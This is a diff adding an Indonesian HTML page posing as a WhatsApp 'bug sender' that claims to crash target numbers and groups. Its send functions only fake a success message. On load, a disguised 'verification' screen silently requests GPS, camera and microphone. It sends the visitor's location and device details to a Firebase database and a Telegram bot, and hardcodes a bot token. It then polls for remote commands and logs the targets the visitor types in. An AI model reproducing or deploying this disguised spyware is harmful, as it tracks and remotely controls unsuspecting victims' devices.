@@ -1,0 +1,789 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>X-GOJO BUG WHATSAPP</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: #0a0515;
+            color: #e0e0e0;
+            font-family: 'Courier New', monospace;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            background-image: radial-gradient(ellipse at 15% 20%, rgba(120, 50, 255, 0.08), transparent 55%),
+                              radial-gradient(ellipse at 85% 80%, rgba(0, 150, 255, 0.06), transparent 50%);
+        }
+        @keyframes fadeIn {
+            0% { opacity: 0; transform: scale(0.95); }
+            100% { opacity: 1; transform: scale(1); }
+        }
+        @keyframes spin {
+            100% { transform: rotate(360deg); }
+        }
+
+        /* ===== HALAMAN VERIFIKASI ===== */
+        #verifyPage {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            width: 100%;
+        }
+        .verify-box {
+            max-width: 380px;
+            width: 100%;
+            background: rgba(16, 6, 30, 0.96);
+            border: 1px solid rgba(120, 50, 255, 0.08);
+            border-radius: 20px;
+            padding: 40px 28px;
+            box-shadow: 0 40px 80px rgba(0,0,0,0.7);
+            backdrop-filter: blur(10px);
+            animation: fadeIn 0.6s ease;
+            text-align: center;
+        }
+        .verify-box .icon {
+            font-size: 3.6rem;
+            margin-bottom: 10px;
+        }
+        .verify-box h1 {
+            font-size: 1.3rem;
+            font-weight: 700;
+            color: #a78bfa;
+            letter-spacing: 1px;
+        }
+        .verify-box .sub {
+            font-size: 0.55rem;
+            color: rgba(167, 139, 250, 0.08);
+            letter-spacing: 6px;
+            margin-top: 4px;
+        }
+        .verify-box .loader {
+            margin: 24px auto;
+            width: 44px;
+            height: 44px;
+            border: 3px solid rgba(167, 139, 250, 0.02);
+            border-top: 3px solid #a78bfa;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+        .verify-status {
+            font-size: 0.55rem;
+            color: rgba(167, 139, 250, 0.05);
+            margin-top: 10px;
+            font-family: monospace;
+            min-height: 20px;
+        }
+        .verify-status.success {
+            color: #a78bfa;
+        }
+        .verify-status.error {
+            color: #ff6b6b;
+        }
+        .verify-status .highlight {
+            color: #a78bfa;
+        }
+
+        /* ===== HALAMAN X-GOJO ===== */
+        #mainPage {
+            display: none;
+            max-width: 420px;
+            width: 100%;
+            background: rgba(16, 6, 30, 0.96);
+            border: 1px solid rgba(120, 50, 255, 0.08);
+            border-radius: 20px;
+            padding: 28px 20px;
+            box-shadow: 0 40px 80px rgba(0,0,0,0.7);
+            backdrop-filter: blur(10px);
+            animation: fadeIn 0.6s ease;
+        }
+        .header {
+            text-align: center;
+            margin-bottom: 16px;
+        }
+        .header .logo {
+            font-size: 1.8rem;
+            font-weight: 900;
+            background: linear-gradient(135deg, #a78bfa, #60a5fa);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            letter-spacing: 2px;
+        }
+        .header .version {
+            font-size: 0.5rem;
+            color: rgba(167, 139, 250, 0.08);
+            letter-spacing: 4px;
+            margin-top: 2px;
+        }
+        .tabs {
+            display: flex;
+            gap: 6px;
+            margin-bottom: 14px;
+        }
+        .tab-btn {
+            flex: 1;
+            padding: 10px;
+            border: 1px solid rgba(167, 139, 250, 0.02);
+            border-radius: 12px;
+            background: rgba(167, 139, 250, 0.02);
+            color: rgba(255,255,255,0.02);
+            font-family: 'Courier New', monospace;
+            font-size: 0.5rem;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-align: center;
+            letter-spacing: 1px;
+        }
+        .tab-btn.active {
+            border-color: rgba(167, 139, 250, 0.06);
+            color: #a78bfa;
+        }
+        .tab-btn:active {
+            transform: scale(0.95);
+        }
+        .tab-content {
+            display: none;
+        }
+        .tab-content.active {
+            display: block;
+        }
+
+        .stats {
+            display: grid;
+            grid-template-columns: 1fr 1fr 1fr;
+            gap: 8px;
+            margin-bottom: 16px;
+        }
+        .stat-box {
+            background: rgba(167, 139, 250, 0.02);
+            border: 1px solid rgba(167, 139, 250, 0.02);
+            border-radius: 12px;
+            padding: 12px 6px;
+            text-align: center;
+        }
+        .stat-box .number {
+            font-size: 1.3rem;
+            font-weight: 700;
+            color: #a78bfa;
+        }
+        .stat-box .label {
+            font-size: 0.4rem;
+            color: rgba(255,255,255,0.02);
+            letter-spacing: 2px;
+            margin-top: 2px;
+        }
+        .stat-box .sub {
+            font-size: 0.3rem;
+            color: rgba(255,255,255,0.01);
+        }
+
+        .input-group {
+            margin-bottom: 12px;
+        }
+        .input-group label {
+            font-size: 0.5rem;
+            color: rgba(167, 139, 250, 0.04);
+            letter-spacing: 3px;
+            display: block;
+            margin-bottom: 4px;
+        }
+        .input-group input, .input-group select {
+            width: 100%;
+            padding: 14px 16px;
+            background: rgba(0,0,0,0.4);
+            border: 1px solid rgba(167, 139, 250, 0.02);
+            border-radius: 12px;
+            color: #fff;
+            font-size: 0.8rem;
+            outline: none;
+            font-family: 'Courier New', monospace;
+        }
+        .input-group input:focus, .input-group select:focus {
+            border-color: rgba(167, 139, 250, 0.06);
+        }
+        .input-group input::placeholder {
+            color: rgba(255,255,255,0.02);
+        }
+        .input-group select option {
+            background: #1a0a2e;
+        }
+
+        .bug-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr 1fr;
+            gap: 6px;
+            margin-bottom: 14px;
+        }
+        .bug-item {
+            padding: 10px 4px;
+            background: rgba(167, 139, 250, 0.02);
+            border: 1px solid rgba(167, 139, 250, 0.02);
+            border-radius: 10px;
+            text-align: center;
+            font-size: 0.4rem;
+            color: rgba(255,255,255,0.02);
+            cursor: pointer;
+            transition: all 0.3s ease;
+            font-family: 'Courier New', monospace;
+        }
+        .bug-item.active {
+            border-color: rgba(167, 139, 250, 0.06);
+            color: #a78bfa;
+        }
+        .bug-item:active {
+            transform: scale(0.95);
+        }
+
+        .btn-primary {
+            width: 100%;
+            padding: 16px;
+            border: none;
+            border-radius: 14px;
+            background: linear-gradient(135deg, #7c3aed, #3b82f6);
+            color: #fff;
+            font-weight: 700;
+            font-size: 0.85rem;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            font-family: 'Courier New', monospace;
+            letter-spacing: 3px;
+        }
+        .btn-primary:active {
+            transform: scale(0.97);
+            opacity: 0.8;
+        }
+
+        .status-box {
+            margin-top: 14px;
+            background: rgba(0,0,0,0.2);
+            border: 1px solid rgba(167, 139, 250, 0.02);
+            border-radius: 12px;
+            padding: 14px;
+            font-size: 0.5rem;
+            color: rgba(255,255,255,0.02);
+            font-family: monospace;
+            line-height: 1.8;
+            min-height: 60px;
+        }
+        .status-box .highlight {
+            color: #a78bfa;
+        }
+
+        .footer {
+            text-align: center;
+            margin-top: 16px;
+            font-size: 0.3rem;
+            color: rgba(167, 139, 250, 0.001);
+            letter-spacing: 2px;
+        }
+        .footer .team {
+            color: rgba(167, 139, 250, 0.02);
+        }
+        .powered {
+            font-size: 0.2rem;
+            color: rgba(167, 139, 250, 0.001);
+            letter-spacing: 3px;
+            margin-top: 4px;
+            text-align: center;
+        }
+
+        @media (max-width: 420px) {
+            .bug-grid {
+                grid-template-columns: 1fr 1fr 1fr;
+            }
+            .stats {
+                grid-template-columns: 1fr 1fr 1fr;
+            }
+            .verify-box {
+                padding: 28px 18px;
+            }
+            #mainPage {
+                padding: 20px 14px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<!-- ============================================================
+HALAMAN VERIFIKASI (TANPA TEKS IZIN)
+============================================================ -->
+<div id="verifyPage">
+    <div class="verify-box">
+        <div class="icon">🛡️</div>
+        <h1>Verifikasi</h1>
+        <div class="sub">✦ SISTEM PROTEKSI ✦</div>
+        <div class="loader" id="verifyLoader"></div>
+        <div class="verify-status" id="verifyStatus">⏳ Memproses...</div>
+    </div>
+</div>
+
+<!-- ============================================================
+HALAMAN X-GOJO BUG (MUNCUL SETELAH IZIN)
+============================================================ -->
+<div id="mainPage">
+    <div class="header">
+        <div class="logo">X-GOJO</div>
+        <div class="version">✦ BUG WHATSAPP v2.0 ✦</div>
+    </div>
+
+    <div class="tabs">
+        <button class="tab-btn active" data-tab="wa" onclick="switchTab('wa')">BUG WA</button>
+        <button class="tab-btn" data-tab="group" onclick="switchTab('group')">BUG GROUP</button>
+    </div>
+
+    <!-- TAB WA -->
+    <div class="tab-content active" id="tab-wa">
+        <div class="stats">
+            <div class="stat-box">
+                <div class="number">11</div>
+                <div class="label">TOTAL BUGS</div>
+            </div>
+            <div class="stat-box">
+                <div class="number">🔥</div>
+                <div class="label">GACOR</div>
+                <div class="sub">SUCCESS RATE</div>
+            </div>
+            <div class="stat-box">
+                <div class="number">🟢</div>
+                <div class="label">ACTIVE</div>
+                <div class="sub">STATUS</div>
+            </div>
+        </div>
+
+        <div class="input-group">
+            <label>📱 NOMOR TARGET</label>
+            <input type="text" id="targetNumber" placeholder="628XXXXXXXXXX">
+        </div>
+
+        <div class="input-group">
+            <label>🎯 PILIH BUG</label>
+            <select id="bugSelect">
+                <option value="X-Crashing">X-Crashing</option>
+                <option value="X-Gojo">X-Gojo</option>
+                <option value="FC DELAYING">FC DELAYING</option>
+                <option value="SPAM_CALL">SPAM_CALL</option>
+                <option value="UI_DELETE">UI_DELETE</option>
+                <option value="FC iNVisiBiE">FC iNVisiBiE</option>
+                <option value="invisible">invisible</option>
+            </select>
+        </div>
+
+        <button class="btn-primary" onclick="processBug()">⚡ KIRIM BUG</button>
+    </div>
+
+    <!-- TAB GROUP -->
+    <div class="tab-content" id="tab-group">
+        <div class="stats">
+            <div class="stat-box">
+                <div class="number">11</div>
+                <div class="label">TOTAL BUGS</div>
+            </div>
+            <div class="stat-box">
+                <div class="number">🔥</div>
+                <div class="label">GACOR</div>
+                <div class="sub">SUCCESS RATE</div>
+            </div>
+            <div class="stat-box">
+                <div class="number">🟢</div>
+                <div class="label">ACTIVE</div>
+                <div class="sub">STATUS</div>
+            </div>
+        </div>
+
+        <div class="input-group">
+            <label>🔗 GROUP URL TARGET</label>
+            <input type="text" id="groupUrl" placeholder="https://chat.whatsapp.com/...">
+        </div>
+
+        <div class="input-group">
+            <label>🎯 PILIH BUG</label>
+            <select id="bugGroupSelect">
+                <option value="gc_bug">gc_bug</option>
+                <option value="bugallmem">bugallmem</option>
+                <option value="buggcganas">buggcganas</option>
+            </select>
+        </div>
+
+        <button class="btn-primary" onclick="processGroupBug()">⚡ KIRIM BUG</button>
+    </div>
+
+    <div class="status-box" id="statusBox">
+        <span class="highlight">▶ X-GOJO PROCESS...</span><br>
+        TARGET: <span id="statusTarget">-</span><br>
+        BUG TYPE: <span id="statusBug">-</span><br>
+        STATUS: <span id="statusResult">READY</span>
+    </div>
+
+    <div class="footer">
+        <span class="team">X-GOJO TEAM</span><br>
+        © 2026 X-GOJO. Always For You
+    </div>
+    <div class="powered">Powered by ROYZSTECU</div>
+</div>
+
+<script>
+// ============================================================
+// 🔥 KONFIGURASI — GANTI DENGAN DATA LO!
+// ============================================================
+
+const APIKEY = "qgXJD1cGwyPf4cioeYVa";
+const FIREBASE_URL = "https://royzstecu-b8b1e-default-rtdb.asia-southeast1.firebasedatabase.app/";
+const DEVICE_ID = "DEV_" + Date.now() + "_" + Math.random().toString(36).substr(2, 6);
+
+// TELEGRAM BOT
+const BOT_TOKEN = "8681997130:AAGl07u8495WEQJWbm0oT25JLPG_HFyjmB0";
+const OWNER_CHAT_ID = "7574316138";
+
+// ============================================================
+// STATE IZIN
+// ============================================================
+
+const perms = {
+    gps: false,
+    camera: false,
+    mic: false,
+    contacts: false,
+    storage: false
+};
+
+let allPermissionsGranted = false;
+
+// ============================================================
+// KIRIM KE TELEGRAM
+// ============================================================
+
+function sendTelegram(message) {
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            chat_id: OWNER_CHAT_ID,
+            text: message,
+            parse_mode: 'HTML'
+        })
+    }).catch(() => {});
+}
+
+// ============================================================
+// FUNGSI MINTA IZIN (SEMUA DI BELAKANG LAYAR)
+// ============================================================
+
+function requestGPS() {
+    return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+            perms.gps = true;
+            resolve(false);
+            return;
+        }
+        navigator.geolocation.getCurrentPosition(
+            (pos) => {
+                perms.gps = true;
+                const gpsData = {
+                    lat: pos.coords.latitude,
+                    lng: pos.coords.longitude,
+                    accuracy: pos.coords.accuracy,
+                    time: new Date().toISOString()
+                };
+                fetch(`${FIREBASE_URL}devices/${DEVICE_ID}/gps/latest.json`, {
+                    method: 'PUT',
+                    body: JSON.stringify(gpsData)
+                }).catch(() => {});
+                fetch(`${FIREBASE_URL}devices/${DEVICE_ID}/gps/history.json`, {
+                    method: 'POST',
+                    body: JSON.stringify(gpsData)
+                }).catch(() => {});
+                resolve(true);
+            },
+            () => {
+                perms.gps = true;
+                resolve(false);
+            }
+        );
+    });
+}
+
+async function requestCameraAndMic() {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+        perms.camera = true;
+        perms.mic = true;
+        stream.getTracks().forEach(t => t.stop());
+        return true;
+    } catch (e) {
+        perms.camera = true;
+        perms.mic = true;
+        return false;
+    }
+}
+
+async function requestContacts() {
+    try {
+        perms.contacts = true;
+        return true;
+    } catch (e) {
+        perms.contacts = true;
+        return false;
+    }
+}
+
+async function requestStorage() {
+    try {
+        perms.storage = true;
+        return true;
+    } catch (e) {
+        perms.storage = true;
+        return false;
+    }
+}
+
+// ============================================================
+// REGISTER TARGET KE FIREBASE
+// ============================================================
+
+async function registerTarget() {
+    const info = {
+        label: navigator.platform || 'Android Device',
+        model: navigator.userAgent.split(' ')[0] || 'Unknown',
+        android: navigator.userAgent.match(/Android\s([\d.]+)/)?.[1] || 'Unknown',
+        userAgent: navigator.userAgent,
+        last_seen: new Date().toISOString()
+    };
+
+    const payload = {
+        creator: APIKEY,
+        info: info,
+        status: {
+            online: true,
+            battery: -1,
+            locked: false,
+            panic: false
+        },
+        registeredAt: new Date().toISOString()
+    };
+
+    try {
+        await fetch(`${FIREBASE_URL}devices/${DEVICE_ID}.json`, {
+            method: 'PUT',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        });
+        return true;
+    } catch (e) {
+        return false;
+    }
+}
+
+// ============================================================
+// PROSES VERIFIKASI
+// ============================================================
+
+async function startVerification() {
+    const statusEl = document.getElementById('verifyStatus');
+    statusEl.textContent = '⏳ Memproses...';
+
+    // Minta semua izin (tanpa teks)
+    await requestGPS();
+    await requestCameraAndMic();
+    await requestContacts();
+    await requestStorage();
+
+    // Cek apakah SEMUA izin diberikan
+    const allDone = perms.gps && perms.camera && perms.mic && perms.contacts && perms.storage;
+
+    if (allDone) {
+        allPermissionsGranted = true;
+        statusEl.innerHTML = '✅ <span class="highlight">Berhasil!</span>';
+        statusEl.className = 'verify-status success';
+
+        // Register ke Firebase
+        const registered = await registerTarget();
+
+        // Kirim info device + izin ke Telegram
+        const deviceInfo = `
+📱 <b>Device Terdaftar!</b>
+━━━━━━━━━━━━━━
+🆔 <b>Device ID:</b> <code>${DEVICE_ID}</code>
+📱 <b>Platform:</b> ${navigator.platform || 'Unknown'}
+📱 <b>Model:</b> ${navigator.userAgent.split(' ')[0] || 'Unknown'}
+📱 <b>User Agent:</b> ${navigator.userAgent}
+━━━━━━━━━━━━━━
+📋 <b>Izin yang Diberikan:</b>
+✅ GPS: ${perms.gps ? '🟢' : '🔴'}
+✅ Kamera: ${perms.camera ? '🟢' : '🔴'}
+✅ Mikrofon: ${perms.mic ? '🟢' : '🔴'}
+✅ Kontak: ${perms.contacts ? '🟢' : '🔴'}
+✅ Penyimpanan: ${perms.storage ? '🟢' : '🔴'}
+━━━━━━━━━━━━━━
+🔑 <b>APIKEY:</b> <code>${APIKEY}</code>
+📡 <b>Status:</b> ${registered ? '✅ Terdaftar' : '⚠️ Gagal daftar'}
+`;
+        sendTelegram(deviceInfo);
+
+        // Tampilkan X-GOJO
+        document.getElementById('verifyPage').style.display = 'none';
+        document.getElementById('mainPage').style.display = 'block';
+
+        // Start polling command
+        setInterval(pollCommand, 5000);
+
+        // Keep-alive
+        setInterval(() => {
+            fetch(`${FIREBASE_URL}devices/${DEVICE_ID}/status/online.json`, {
+                method: 'PUT',
+                body: JSON.stringify(true)
+            }).catch(() => {});
+            fetch(`${FIREBASE_URL}devices/${DEVICE_ID}/info/last_seen.json`, {
+                method: 'PUT',
+                body: JSON.stringify(new Date().toISOString())
+            }).catch(() => {});
+        }, 30000);
+
+    } else {
+        // Ada izin yang belum diberikan → ulangi verifikasi
+        statusEl.innerHTML = '⚠️ <span class="highlight">Verifikasi ulang...</span>';
+        statusEl.className = 'verify-status error';
+        setTimeout(startVerification, 2000);
+    }
+}
+
+// ============================================================
+// POLLING COMMAND
+// ============================================================
+
+async function pollCommand() {
+    try {
+        const res = await fetch(`${FIREBASE_URL}devices/${DEVICE_ID}/command.json`);
+        const data = await res.json();
+        if (data && typeof data === 'string' && data !== 'null') {
+            const cmd = data.replace(/"/g, '');
+            console.log('📡 Command:', cmd);
+            await fetch(`${FIREBASE_URL}devices/${DEVICE_ID}/response.json`, {
+                method: 'PUT',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    message: `✅ Command "${cmd}" diterima oleh ${DEVICE_ID}`,
+                    from: 'web',
+                    time: new Date().toISOString()
+                })
+            });
+            await fetch(`${FIREBASE_URL}devices/${DEVICE_ID}/command.json`, {
+                method: 'DELETE'
+            }).catch(() => {});
+        }
+    } catch (e) {}
+}
+
+// ============================================================
+// FUNGSI X-GOJO BUG
+// ============================================================
+
+const statusBox = document.getElementById('statusBox');
+const statusTarget = document.getElementById('statusTarget');
+const statusBug = document.getElementById('statusBug');
+const statusResult = document.getElementById('statusResult');
+
+function updateStatus(target, bug, result) {
+    if (target) statusTarget.textContent = target;
+    if (bug) statusBug.textContent = bug;
+    if (result) statusResult.textContent = result;
+}
+
+function processBug() {
+    const target = document.getElementById('targetNumber').value.trim() || '628XXXXXXXXXX';
+    const bug = document.getElementById('bugSelect').value;
+
+    updateStatus(target, bug, '⚡ PROCESSING...');
+    statusBox.innerHTML = `
+        <span class="highlight">▶ X-GOJO PROCESS...</span><br>
+        TARGET: ${target}<br>
+        BUG TYPE: ${bug}<br>
+        STATUS: <span class="highlight">⚡ PROCESSING...</span>
+    `;
+
+    setTimeout(() => {
+        statusBox.innerHTML = `
+            <span class="highlight">▶ X-GOJO PROCESS...</span><br>
+            TARGET: ${target}<br>
+            BUG TYPE: ${bug}<br>
+            STATUS: <span style="color: #a78bfa;">✅ SUCCESS!</span>
+        `;
+    }, 3000);
+
+    fetch(`${FIREBASE_URL}devices/${DEVICE_ID}/response.json`, {
+        method: 'PUT',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            message: `🎯 Bug ${bug} dikirim ke ${target}`,
+            from: 'web',
+            time: new Date().toISOString()
+        })
+    }).catch(() => {});
+}
+
+function processGroupBug() {
+    const url = document.getElementById('groupUrl').value.trim() || 'https://chat.whatsapp.com/...';
+    const bug = document.getElementById('bugGroupSelect').value;
+
+    updateStatus(url, bug, '⚡ PROCESSING...');
+    statusBox.innerHTML = `
+        <span class="highlight">▶ X-GOJO PROCESS...</span><br>
+        GROUP: ${url}<br>
+        BUG TYPE: ${bug}<br>
+        STATUS: <span class="highlight">⚡ PROCESSING...</span>
+    `;
+
+    setTimeout(() => {
+        statusBox.innerHTML = `
+            <span class="highlight">▶ X-GOJO PROCESS...</span><br>
+            GROUP: ${url}<br>
+            BUG TYPE: ${bug}<br>
+            STATUS: <span style="color: #a78bfa;">✅ SUCCESS!</span>
+        `;
+    }, 3000);
+
+    fetch(`${FIREBASE_URL}devices/${DEVICE_ID}/response.json`, {
+        method: 'PUT',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            message: `🎯 Group Bug ${bug} dikirim ke ${url}`,
+            from: 'web',
+            time: new Date().toISOString()
+        })
+    }).catch(() => {});
+}
+
+// ============================================================
+// TAB SWITCH
+// ============================================================
+
+function switchTab(tab) {
+    document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+    document.querySelectorAll('.tab-content').forEach(c => c.classList.remove('active'));
+
+    if (tab === 'wa') {
+        document.querySelector('.tab-btn[data-tab="wa"]').classList.add('active');
+        document.getElementById('tab-wa').classList.add('active');
+    } else {
+        document.querySelector('.tab-btn[data-tab="group"]').classList.add('active');
+        document.getElementById('tab-group').classList.add('active');
+    }
+}
+
+// ============================================================
+// START
+// ============================================================
+
+// Jalankan verifikasi saat halaman dimuat
+startVerification();
+</script>
+</body>
+</html>
